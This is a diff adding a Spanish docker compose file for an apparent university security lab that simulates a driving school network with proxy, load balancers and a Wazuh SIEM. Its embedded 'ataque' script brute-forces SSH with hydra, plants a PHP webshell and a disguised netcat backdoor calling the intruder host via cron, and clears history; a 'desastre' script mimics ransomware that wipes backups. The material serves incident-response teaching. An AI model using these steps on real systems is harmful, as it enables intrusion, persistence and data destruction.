@@ -1,0 +1,511 @@
+# ═══════════════════════════════════════════════════════════════════════════════════════════════════════════
+#  SAD · Práctica 3 · AUTOESCUELA FARO · auditoría y alta disponibilidad · el escenario
+#
+#      Oficina 10.80.0.0/24          «Internet» 198.18.80.0/24             Servidores 10.80.1.0/24
+#      proxy .2                      web .10 · intruso .66 · calle .80     web .10 · datos .20 · auditor .50
+#      secretaria .20 · aula .30     lb1 .11 · lb2 .12 · proxy .2          lb1 .11 · lb2 .12 · test1 .31 · test2 .32
+#                                    teorica.faro.test = 198.18.80.100     Gestión 10.80.9.0/24: siem .40
+#
+#  Se maneja con docker compose desde esta carpeta (lo tienes en el paso 0 del enunciado):
+#      docker compose up -d                  arranca (la primera vez construye las imágenes: unos minutos)
+#      docker compose ps                     qué máquinas están en marcha
+#      docker compose exec web bash          entra en una máquina (sales con exit)
+#      docker compose restart proxy          vuelve a arrancar una máquina con tu configuración
+#      docker compose stop siem              para el SIEM cuando ya no lo uses (es lo que más memoria gasta)
+#      docker compose down                   lo para todo (lo que has escrito en tus carpetas se queda)
+#
+#  PARTE 1 · LA FÁBRICA. Cómo se construyen las máquinas. No hace falta que la leas ni que la toques:
+#  baja hasta «PARTE 2 · LAS MÁQUINAS».
+# ═══════════════════════════════════════════════════════════════════════════════════════════════════════════
+name: faro-p3
+
+x-imagen-maquina: &imagen-maquina |
+  FROM debian:trixie-slim
+  RUN apt-get update && DEBIAN_FRONTEND=noninteractive apt-get install -y --no-install-recommends \
+        iproute2 iputils-ping curl ca-certificates procps psmisc less nano vim-tiny jq file nmap netcat-openbsd hydra openssh-server openssh-client sshpass rsyslog cron nginx-light redis-server redis-tools yara squid apache2-utils goaccess haproxy keepalived nftables restic restic-rest-server \
+      && rm -rf /var/lib/apt/lists/* && rm -f /etc/nginx/sites-enabled/default
+  COPY <<'FIN' /usr/local/bin/faro
+  #!/bin/bash
+  # Arranque de cada máquina de la Autoescuela Faro. Cada una hace su papel según ROL (lo pone compose.yaml).
+  set -u
+  ROL=$${ROL:-?}
+
+  # El prompt de cada máquina, de un color, para no confundirse de terminal
+  case "$$ROL" in
+    auditor|secretaria|aula) C=32 ;; intruso) C=31 ;; web|test1|test2) C=33 ;;
+    datos|nuevo) C=34 ;; proxy) C=36 ;; lb1|lb2) C=35 ;; *) C=37 ;;
+  esac
+  grep -q "PS1=" /root/.bashrc || echo "PS1='\[\e[1;$${C}m\]$${ROL}\[\e[0m\]:\w# '" >> /root/.bashrc
+
+  # Las tarjetas de red se llaman como su red (oficina, servidores, internet), no eth0 y eth1, que cambian de orden
+  for dev in $$(ls /sys/class/net); do
+    [ "$$dev" = lo ] && continue
+    case "$$(ip -4 -o addr show dev "$$dev" | awk '{print $$4}')" in
+      10.80.0.*) red=oficina ;; 10.80.1.*) red=servidores ;; 198.18.80.*) red=internet ;; *) continue ;;
+    esac
+    [ "$$dev" = "$$red" ] && continue
+    ip link set "$$dev" down && ip link set "$$dev" name "$$red" && ip link set "$$red" up
+  done
+  sleep 1
+
+  # Lo que se crea aquí dentro es de root y desde tu ordenador no podrías editarlo: cada 2 s pasa a ser tuyo
+  for d in /lab /evidencias /etc/faro /etc/squid/faro; do
+    [ -d "$$d" ] && ( while sleep 2; do find "$$d" ! -user "$$(stat -c %u "$$d")" -exec chown -h "$$(stat -c %u:%g "$$d")" {} + 2>/dev/null; done ) &
+  done
+
+  # El registro del sistema (los accesos por SSH quedan en /var/log/auth.log) y un SSH «de toda la vida»
+  syslog() { sed -i '/imklog/s/^/#/' /etc/rsyslog.conf; rm -f /run/rsyslogd.pid; rsyslogd; }
+  ssh_faro() { echo "PerSourcePenalties no" > /etc/ssh/sshd_config.d/faro.conf; mkdir -p /run/sshd; ssh-keygen -A >/dev/null 2>&1; /usr/sbin/sshd; }
+
+  case "$$ROL" in
+    auditor)
+      # Tu ordenador de auditoría: nmap, hydra, curl, redis-cli, el cliente SSH y un diccionario de contraseñas
+      ;;
+
+    web)
+      # La web de la autoescuela: citas para las clases prácticas y la subida de documentos para la matrícula
+      if [ ! -e /etc/faro-sembrado ]; then
+        echo "root:$$(head -c 12 /dev/urandom | base64)" | chpasswd
+        useradd -m -s /bin/bash profesor && echo "profesor:volante1" | chpasswd
+        mkdir -p /var/www/faro/subidas /var/www/faro/copias
+        cat > /var/www/faro/index.html <<'HTML'
+  <!doctype html><html lang="es"><meta charset="utf-8"><title>Autoescuela Faro</title>
+  <h1>Autoescuela Faro</h1><p>Carné B, moto y camión. Pide tu clase práctica y sube tu documentación.</p>
+  <form action="/subidas/" method="post" enctype="multipart/form-data">DNI y certificado médico: <input type="file" name="doc"></form>
+  </html>
+  HTML
+        printf 'User-agent: *\nDisallow: /copias/\n' > /var/www/faro/robots.txt
+        cat > /var/www/faro/copias/alumnos-2026.csv <<'CSV'
+  dni;nombre;telefono;permiso;apto_psicotecnico
+  31245678K;Lucía Romero Vega;612345678;B;si (con gafas)
+  48765432M;Hugo Delgado Pino;698765432;A2;si
+  75123456Z;Sara Benítez Ruiz;655443322;B;pendiente
+  CSV
+        echo "foto de prueba" > /var/www/faro/subidas/dni-0001.jpg
+        chown -R profesor /var/www/faro/subidas      # el profesor sube aquí la documentación de los alumnos
+        touch /etc/faro-sembrado
+      fi
+      cat > /etc/nginx/sites-enabled/faro <<'CONF'
+  server {
+    listen 80 default_server;
+    root /var/www/faro;
+    server_tokens on;
+    location /copias/ { autoindex on; }
+  }
+  CONF
+      syslog; ssh_faro; nginx; cron
+      ;;
+
+    datos)
+      # El servidor de datos: los expedientes de los alumnos (/srv/faro), las notas de los test (Redis)
+      # y, en el bloque B, el disco externo de las copias (/mnt/usb)
+      if [ ! -d /srv/faro ]; then
+        mkdir -p /srv/faro/alumnos /srv/faro/expedientes /srv/faro/facturas /srv/faro/tmp
+        n=0
+        echo "dni;nombre;telefono;email;permiso;apto_psicotecnico;observaciones_medicas" > /srv/faro/alumnos/alumnos.csv
+        for nom in "Lucía Romero Vega" "Hugo Delgado Pino" "Sara Benítez Ruiz" "Mario Gil Torres" "Alba Ortega Sanz" \
+                   "Iker Navarro Cano" "Noa Prieto León" "Pablo Vidal Mora" "Elena Rubio Gallo" "Adrián Soler Peña"; do
+          n=$$((n + 1)); num=$$((31000000 + n * 1234567))
+          echo "$${num}$$(echo TRWAGMYFPDXBNJZSQVHLCKE | cut -c$$((num % 23 + 1)));$$nom;6$${n}0$${n}1$${n}2$${n};alumno$${n}@correo.test;B;si;$$([ $$((n % 3)) = 0 ] && echo 'lentes correctoras' || echo '-')" >> /srv/faro/alumnos/alumnos.csv
+          head -c $$((20000 + n * 997)) /dev/zero | tr '\0' "$$n" > "/srv/faro/expedientes/expediente-$$(printf %03d $$n).pdf"
+        done
+        for m in 10 11 12 01; do for i in 1 2 3 4; do echo "Factura $$m-$$i · Autoescuela Faro" > "/srv/faro/facturas/fact-$$m-$$i.pdf"; done; done
+        for i in 1 2 3 4 5; do head -c 300000 /dev/zero > "/srv/faro/tmp/sesion-$$i.bin"; done
+        head -c 50000 /dev/zero > /srv/faro/expedientes/subiendo-011.part
+        head -c 50000 /dev/zero > /srv/faro/expedientes/subiendo-012.part
+      fi
+      syslog; ssh_faro
+      redis-server --port 6390 --bind 0.0.0.0 --protected-mode no --daemonize yes >/dev/null
+      redis-cli -p 6390 set test:lucia "aprobado 29/30" >/dev/null 2>&1
+      redis-cli -p 6390 set test:hugo "suspenso 25/30" >/dev/null 2>&1
+      mkdir -p /mnt/usb
+      cron
+      ;;
+
+    intruso)
+      # Alguien de Internet. En el bloque A lanzas su ataque tú, en un entorno controlado:  ataque
+      ;;
+
+    proxy)
+      # Squid con TU configuración (proxy/squid.conf) y, si existe, TU desvío del modo transparente (proxy/transparente.nft)
+      mkdir -p /var/log/squid /var/spool/squid && chown -R proxy:proxy /var/log/squid /var/spool/squid
+      ln -sf /etc/squid/faro/squid.conf /etc/squid/squid.conf
+      grep -qs '^ *table' /etc/squid/faro/transparente.nft && { nft flush ruleset; nft -f /etc/squid/faro/transparente.nft || echo "nftables: transparente.nft tiene un error"; }
+      if [ -s /etc/squid/faro/squid.conf ]; then
+        rm -f /run/squid.pid
+        squid -z --foreground >/dev/null 2>&1
+        squid || echo "squid: la configuración tiene un error (docker compose exec proxy squid -k parse te dice cuál)"
+      fi
+      ;;
+
+    secretaria)
+      # El PC de la secretaría (Ana y Luis): solo sale a Internet por el proxy. «trafico» simula una mañana (A8)
+      ;;
+
+    aula)
+      # El PC del aula de teórica: no sabe que hay proxy. Su puerta de enlace es el proxy (modo transparente)
+      ip route replace default via 10.80.0.2 dev oficina
+      ;;
+
+    calle)
+      # «Internet»: las webs de fuera y, desde aquí, los alumnos que hacen el test en la plataforma de teórica
+      mkdir -p /srv/dgt /srv/todotest /srv/apuestas /srv/redsocial /srv/cursos
+      echo '<h1>DGT · Sede electrónica</h1><p>Cita previa y consulta de puntos.</p>' > /srv/dgt/index.html
+      for i in 1 2 3; do echo "<h1>Señal $$i</h1>" > /srv/dgt/senal-$$i.html; done
+      echo '<h1>TodoTest</h1><p>Test de práctica del examen teórico.</p>' > /srv/todotest/index.html
+      echo '<h1>Apuestas deportivas</h1>' > /srv/apuestas/index.html
+      echo '<h1>Red social</h1>' > /srv/redsocial/index.html
+      echo '<h1>Cursos de conducción</h1><a href="manual.pdf">Manual</a> · <a href="rotondas.mp4">Vídeo</a>' > /srv/cursos/index.html
+      head -c 200000 /dev/zero > /srv/cursos/manual.pdf
+      for v in rotondas.mp4 adelantar.MKV aparcar.avi; do head -c 300000 /dev/zero > /srv/cursos/$$v; done
+      cat > /etc/nginx/conf.d/sitios.conf <<'CONF'
+  server { listen 80; server_name dgt.test;      root /srv/dgt;      expires 1h; }
+  server { listen 80; server_name todotest.test; root /srv/todotest; expires 1h; }
+  server { listen 80; server_name apuestas.test; root /srv/apuestas; }
+  server { listen 80; server_name redsocial.test www.redsocial.test; root /srv/redsocial; }
+  server { listen 80; server_name cursos.test;   root /srv/cursos;   expires 1h; }
+  CONF
+      nginx
+      ;;
+
+    test1|test2)
+      # Un nodo de la plataforma de teórica. El examen que estás haciendo se guarda en la memoria de ESTE nodo
+      mkdir -p /srv/teorica
+      cat > /srv/teorica/index.html <<HTML
+  <!doctype html><html lang="es"><meta charset="utf-8"><title>Teórica online · Autoescuela Faro</title>
+  <h1>Teórica online</h1><p>Test de 30 preguntas. Tu examen en curso está guardado en este nodo.</p><p><small>Servido por $${ROL}</small></p></html>
+  HTML
+      echo "ok $${ROL}" > /srv/teorica/salud
+      cat > /etc/nginx/conf.d/teorica.conf <<CONF
+  log_format faro '\$$remote_addr xff=\$$http_x_forwarded_for [\$$time_local] "\$$request" \$$status';
+  server {
+    listen 80 default_server;
+    root /srv/teorica;
+    access_log /var/log/nginx/access.log faro;
+    add_header X-Nodo $${ROL} always;
+    location = /salud { access_log off; default_type text/plain; }
+  }
+  CONF
+      nginx
+      ;;
+
+    lb1|lb2)
+      # Los dos balanceadores: TU HAProxy (balanceadores/haproxy.cfg, el mismo en los dos) y TU Keepalived (lb1.conf o lb2.conf)
+      # Solo se arrancan cuando ya tienen algo tuyo: un «frontend» en haproxy.cfg y un «vrrp_instance» en lbN.conf
+      if grep -qs '^ *frontend' /etc/faro/haproxy.cfg; then
+        haproxy -c -q -f /etc/faro/haproxy.cfg && haproxy -D -p /run/haproxy.pid -f /etc/faro/haproxy.cfg \
+          || echo "haproxy: la configuración tiene un error (haproxy -c -f /etc/faro/haproxy.cfg te dice cuál)"
+      fi
+      if grep -qs '^ *vrrp_instance' "/etc/faro/$${ROL}.conf"; then
+        keepalived -t -f "/etc/faro/$${ROL}.conf" >/dev/null 2>&1 \
+          && keepalived -f "/etc/faro/$${ROL}.conf" -G --log-file=/var/log/keepalived.log --flush-log-file -p /run/keepalived.pid \
+          || echo "keepalived: $${ROL}.conf tiene un error (keepalived -t -f /etc/faro/$${ROL}.conf te dice cuál)"
+      fi
+      ;;
+
+    nube)
+      # Las copias fuera de la sede: rest-server, con usuario y contraseña. Sus opciones, en OPCIONES (compose.yaml)
+      mkdir -p /datos
+      [ -f /datos/.htpasswd ] || htpasswd -B -b -c /datos/.htpasswd faro Nube-Faro-27 >/dev/null 2>&1
+      restic-rest-server --path /datos --listen :8000 --private-repos $${OPCIONES:-} >/var/log/nube.log 2>&1 &
+      ;;
+
+    nuevo)
+      # El equipo de reemplazo: un servidor recién instalado, sin los datos de la autoescuela
+      ;;
+  esac
+
+  echo "$$ROL listo"
+  exec sleep infinity
+  FIN
+  COPY <<'FIN' /usr/local/bin/ataque
+  #!/bin/bash
+  # El ataque del bloque A, DE VERDAD, desde «intruso» (198.18.80.66) contra la web de la autoescuela.
+  # Lo lanzas tú, una vez:  docker compose exec intruso ataque
+  #   1. Mira la web y prueba la puerta del SSH
+  #   2. Fuerza bruta contra el usuario «profesor» con un diccionario (hydra)
+  #   3. Entra, deja una webshell y una puerta trasera que llama a casa (y que vuelve sola cada 5 minutos)
+  #   4. Usa la webshell desde fuera
+  set -u
+  WEB=198.18.80.10
+  SSH="-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR -o ConnectTimeout=5"
+
+  echo "1/4 · Reconocimiento"
+  curl -s -o /dev/null "http://$$WEB/"
+  nmap -Pn -n -p 22,80 "$$WEB" >/dev/null 2>&1
+  for c in 123456 toor; do
+    sshpass -p "$$c" ssh $$SSH "root@$$WEB" true 2>/dev/null
+  done
+  sleep 3
+
+  echo "2/4 · Fuerza bruta contra el SSH (usuario profesor)"
+  CLAVE=$$(hydra -l profesor -P /usr/share/faro/diccionario.txt -t 4 -f -q "ssh://$$WEB" 2>/dev/null \
+          | sed -n 's/.*password: \(.*\)$$/\1/p' | head -1)
+  [ -n "$$CLAVE" ] || { echo "   ✘ hydra no ha encontrado la contraseña (¿está arrancada la web?)"; exit 1; }
+  echo "   encontrada"
+  sleep 4
+
+  echo "3/4 · Dentro: la webshell y la puerta trasera"
+  pgrep -f "nc -lk 4444" >/dev/null || (nohup nc -lk 4444 >/dev/null 2>&1 &)
+  sshpass -p "$$CLAVE" ssh $$SSH "profesor@$$WEB" bash -s <<'EOS'
+  cd /var/www/faro/subidas
+  printf '%s\n' '<?php' 'if (isset($$_GET["cmd"])) { system($$_GET["cmd"]); }' '?>' > foto-dni.php
+  mkdir -p ~/.local/.x && cp /usr/bin/nc ~/.local/.x/kworkerd
+  ( crontab -l 2>/dev/null; echo '*/5 * * * * $$HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1' ) | crontab -
+  nohup ~/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1 &
+  history -c
+  EOS
+  sleep 4
+
+  echo "4/4 · Usa la webshell desde fuera"
+  for c in id whoami "cat /etc/passwd"; do
+    curl -s -o /dev/null -A "Mozilla/5.0" "http://$$WEB/subidas/foto-dni.php?cmd=$$(printf %s "$$c" | sed 's/ /%20/g; s#/#%2F#g')"
+    sleep 1
+  done
+  echo "Ataque terminado. Ahora eres el equipo de respuesta: lo primero, lo volátil."
+  FIN
+  COPY <<'FIN' /usr/local/bin/desastre
+  #!/bin/bash
+  # El desastre de la P4 (B4), en la máquina datos:  docker compose exec datos desastre
+  # Un ransomware cifra los datos de la autoescuela, borra el disco externo y, con lo que encuentra en /lab/copia.sh
+  # (la dirección de la nube y su contraseña), intenta borrar también las copias de la nube.
+  set -u
+  echo "1/3 · Cifrando /srv/faro…"
+  find /srv/faro -type f ! -name '*.cifrado' | while read -r f; do
+    base64 "$$f" | rev > "$$f.cifrado" && rm -f "$$f"
+  done
+  echo "Vuestros datos están cifrados. Pagad 2 BTC para recuperarlos." > /srv/faro/LEEME-RESCATE.txt
+
+  echo "2/3 · Borrando el disco externo…"
+  rm -rf /mnt/usb/* /mnt/usb/.[!.]* 2>/dev/null
+
+  echo "3/3 · Buscando la nube en /lab/copia.sh…"
+  NUBE=$$(grep -o 'rest:http[^ "]*' /lab/copia.sh 2>/dev/null | head -1)
+  if [ -z "$$NUBE" ]; then
+    echo "   no hay nube en copia.sh"
+  else
+    export RESTIC_PASSWORD_FILE=/lab/clave
+    IDS=$$(restic -r "$$NUBE" snapshots --no-lock --json 2>/dev/null | grep -o '"short_id":"[^"]*"' | cut -d'"' -f4)
+    if [ -n "$$IDS" ] && restic -r "$$NUBE" forget $$IDS --prune >/dev/null 2>&1; then
+      echo "   ✘ la nube ha dejado borrar las copias: no queda ninguna"
+    else
+      echo "   la nube no ha dejado borrar nada"
+    fi
+  fi
+  echo "Desastre terminado. La máquina datos se da por perdida: se restaura en «nuevo»."
+  FIN
+  COPY <<'FIN' /usr/local/bin/trafico
+  #!/bin/bash
+  # Una mañana de trabajo en la secretaría (A8), por el proxy y con usuario. Se lanza en «secretaria»:  trafico
+  # Ana y Luis piden unas 60 páginas, cada vez en distinto orden y en distinta cantidad, con las contraseñas del A9.
+  set -u
+  PROXY=10.80.0.2:3128
+  declare -A CLAVE=([ana]=Faro-Ana-27 [luis]=Faro-Luis-27)
+  URLS=(http://dgt.test/ http://dgt.test/senal-1.html http://dgt.test/senal-2.html http://dgt.test/senal-3.html
+        http://todotest.test/ http://cursos.test/ http://cursos.test/manual.pdf http://cursos.test/rotondas.mp4
+        http://apuestas.test/ http://www.redsocial.test/)
+  n=$$((50 + RANDOM % 20)); bien=0
+  for ((i = 0; i < n; i++)); do
+    [ $$((RANDOM % 100)) -lt $$((30 + RANDOM % 40)) ] && u=ana || u=luis
+    url=$${URLS[$$((RANDOM % $${#URLS[@]}))]}
+    [ $$((RANDOM % 3)) = 0 ] && url=$${URLS[$$((RANDOM % 2))]}      # las de la DGT, más que las demás
+    codigo=$$(curl -s -o /dev/null -D - -m 5 -x "$$PROXY" -U "$$u:$${CLAVE[$$u]}" "$$url" | awk 'NR==1{print $$2}')
+    codigo=$${codigo:-000}
+    [ "$$codigo" = 407 ] && { echo "✘ El proxy no acepta a $$u (407): ¿están ana y luis en proxy/usuarios con su contraseña del A9?"; exit 1; }
+    [ "$$codigo" = 000 ] && { echo "✘ No llego al proxy ($$PROXY): ¿está arrancado Squid?"; exit 1; }
+    bien=$$((bien + 1))
+  done
+  echo "✔ Una mañana en la secretaría: $$bien peticiones de ana y luis por el proxy. Ahora, el informe (A8)."
+  FIN
+  COPY <<'FIN' /usr/share/faro/diccionario.txt
+  123456
+  password
+  12345678
+  qwerty
+  faro
+  faro2026
+  autoescuela
+  Autoescuela1
+  carnet2026
+  profesor
+  profesor1
+  coche123
+  conducir
+  volante
+  volante1
+  semaforo
+  rotonda
+  abc123
+  111111
+  iloveyou
+  admin
+  admin123
+  letmein
+  verano2026
+  FIN
+  RUN chmod +x /usr/local/bin/faro /usr/local/bin/ataque /usr/local/bin/desastre /usr/local/bin/trafico
+  CMD ["faro"]
+
+x-imagen-siem: &imagen-siem |
+  FROM wazuh/wazuh-manager:4.9.2
+  # Fuera los módulos que solo meten ruido (CIS, inventario, integridad, vulnerabilidades por Internet)
+  RUN f=/var/ossec/data_tmp/permanent/var/ossec/etc/ossec.conf \
+   && sed -i '/<sca>/,/<\/sca>/ s#<enabled>yes</enabled>#<enabled>no</enabled>#' $$f \
+   && sed -i '/<vulnerability-detection>/,/<\/vulnerability-detection>/ s#<enabled>yes</enabled>#<enabled>no</enabled>#' $$f \
+   && sed -i '/<wodle name="syscollector">/,/<\/wodle>/ s#<disabled>no</disabled>#<disabled>yes</disabled>#' $$f \
+   && sed -i '/<rootcheck>/,/<\/rootcheck>/ s#<disabled>no</disabled>#<disabled>yes</disabled>#' $$f \
+   && sed -i '/<syscheck>/,/<\/syscheck>/ s#<disabled>no</disabled>#<disabled>yes</disabled>#' $$f \
+   && printf '%s\n' '<ossec_config>' \
+      '  <localfile><log_format>syslog</log_format><location>/logs/web/auth.log</location></localfile>' \
+      '  <localfile><log_format>apache</log_format><location>/logs/web/nginx/access.log</location></localfile>' \
+      '</ossec_config>' >> $$f
+  # Tus reglas (siem/local_rules.xml) se enlazan al arrancar, con un enlace relativo: Wazuh trabaja encerrado en /var/ossec
+  RUN printf '%s\n' '#!/usr/bin/with-contenv bash' \
+      '[ -s /var/ossec/faro/local_rules.xml ] && ln -sf ../../faro/local_rules.xml /var/ossec/etc/rules/local_rules.xml' \
+      'exit 0' > /etc/cont-init.d/1-faro && chmod +x /etc/cont-init.d/1-faro
+
+x-maquina: &maquina
+  build:
+    dockerfile_inline: *imagen-maquina
+  image: faro-p3
+  cap_add: [NET_ADMIN, NET_RAW]
+  init: true
+  tty: true
+  stdin_open: true
+
+x-nombres: &nombres
+  - "www.faro.test:198.18.80.10"
+  - "teorica.faro.test:198.18.80.100"
+  - "dgt.test:198.18.80.80"
+  - "todotest.test:198.18.80.80"
+  - "apuestas.test:198.18.80.80"
+  - "redsocial.test:198.18.80.80"
+  - "www.redsocial.test:198.18.80.80"
+  - "cursos.test:198.18.80.80"
+
+# ═══════════════════════════════════════════════════════════════════════════════════════════════════════════
+#  PARTE 2 · LAS MÁQUINAS. Esto sí: cada máquina, su papel, sus IP y la carpeta tuya que ve por dentro.
+# ═══════════════════════════════════════════════════════════════════════════════════════════════════════════
+services:
+  # ── UD7 y UD8: la auditoría y el incidente ─────────────────────────────────────────────────────────────────
+  # Tú: el ordenador desde el que auditas la red. Lo que escribes en auditoria/ está aquí dentro en /lab
+  auditor:
+    <<: *maquina
+    hostname: auditor
+    environment: { ROL: auditor }
+    volumes: [./auditoria:/lab]
+    networks: { servidores: { ipv4_address: 10.80.1.50 } }
+
+  # La web de la autoescuela: una tarjeta hacia Internet y otra hacia la red de servidores
+  web:
+    <<: *maquina
+    hostname: web
+    environment: { ROL: web }
+    cap_add: [NET_ADMIN, NET_RAW, SYS_PTRACE]   # SYS_PTRACE: que root vea de quién es cada conexión
+    volumes:
+      - ./incidente:/evidencias       # tu carpeta incidente/: donde guardas las evidencias
+      - registros-web:/var/log        # sus registros, que también lee el SIEM
+    networks:
+      internet: { ipv4_address: 198.18.80.10 }
+      servidores: { ipv4_address: 10.80.1.10 }
+
+  # El servidor de datos: los expedientes y las notas de los test (Redis)
+  datos:
+    <<: *maquina
+    hostname: datos
+    environment: { ROL: datos }
+    networks: { servidores: { ipv4_address: 10.80.1.20 } }
+
+  # Alguien de Internet. Solo se usa para lanzar el ataque (A4)
+  intruso:
+    <<: *maquina
+    hostname: intruso
+    environment: { ROL: intruso }
+    networks: { internet: { ipv4_address: 198.18.80.66 } }
+
+  # El SIEM (Wazuh): lee los registros de la web y da las alertas. Tus reglas, en siem/local_rules.xml
+  siem:
+    build:
+      dockerfile_inline: *imagen-siem
+    image: faro-p3-siem
+    hostname: siem
+    volumes:
+      - ./siem:/var/ossec/faro
+      - registros-web:/logs/web:ro
+    networks: { gestion: { ipv4_address: 10.80.9.40 } }
+
+  # ── UD9 y UD10: el proxy de la oficina y la plataforma de teórica ──────────────────────────────────────────
+  # El proxy de la oficina: su única salida a Internet. Tu configuración, en proxy/
+  proxy:
+    <<: *maquina
+    hostname: proxy
+    environment: { ROL: proxy }
+    extra_hosts: *nombres
+    volumes: [./proxy:/etc/squid/faro]
+    networks:
+      oficina: { ipv4_address: 10.80.0.2 }
+      internet: { ipv4_address: 198.18.80.2 }
+
+  # El PC de la secretaría (Ana y Luis)
+  secretaria:
+    <<: *maquina
+    hostname: secretaria
+    environment: { ROL: secretaria }
+    networks: { oficina: { ipv4_address: 10.80.0.20 } }
+
+  # El PC del aula de teórica: no sabe que hay proxy
+  aula:
+    <<: *maquina
+    hostname: aula
+    environment: { ROL: aula }
+    extra_hosts: *nombres
+    networks: { oficina: { ipv4_address: 10.80.0.30 } }
+
+  # «Internet»: las webs de fuera y los alumnos que hacen el test desde casa
+  calle:
+    <<: *maquina
+    hostname: calle
+    environment: { ROL: calle }
+    extra_hosts: *nombres
+    networks: { internet: { ipv4_address: 198.18.80.80 } }
+
+  # Los dos balanceadores. Tu configuración, en balanceadores/ (los dos ven la misma carpeta)
+  lb1:
+    <<: *maquina
+    hostname: lb1
+    environment: { ROL: lb1 }
+    volumes: [./balanceadores:/etc/faro]
+    networks:
+      internet: { ipv4_address: 198.18.80.11 }
+      servidores: { ipv4_address: 10.80.1.11 }
+  lb2:
+    <<: *maquina
+    hostname: lb2
+    environment: { ROL: lb2 }
+    volumes: [./balanceadores:/etc/faro]
+    networks:
+      internet: { ipv4_address: 198.18.80.12 }
+      servidores: { ipv4_address: 10.80.1.12 }
+
+  # Los dos nodos de la plataforma de teórica
+  test1:
+    <<: *maquina
+    hostname: test1
+    environment: { ROL: test1 }
+    networks: { servidores: { ipv4_address: 10.80.1.31 } }
+  test2:
+    <<: *maquina
+    hostname: test2
+    environment: { ROL: test2 }
+    networks: { servidores: { ipv4_address: 10.80.1.32 } }
+
+# ─── FIN DE LAS MÁQUINAS ───
+
+volumes:
+  registros-web:
+
+networks:
+  oficina:    { internal: true, ipam: { config: [{ subnet: 10.80.0.0/24, gateway: 10.80.0.1 }] } }
+  servidores: { internal: true, ipam: { config: [{ subnet: 10.80.1.0/24, gateway: 10.80.1.1 }] } }
+  internet:   { internal: true, ipam: { config: [{ subnet: 198.18.80.0/24, gateway: 198.18.80.1 }] } }
+  gestion:    { internal: true, ipam: { config: [{ subnet: 10.80.9.0/24, gateway: 10.80.9.1 }] } }
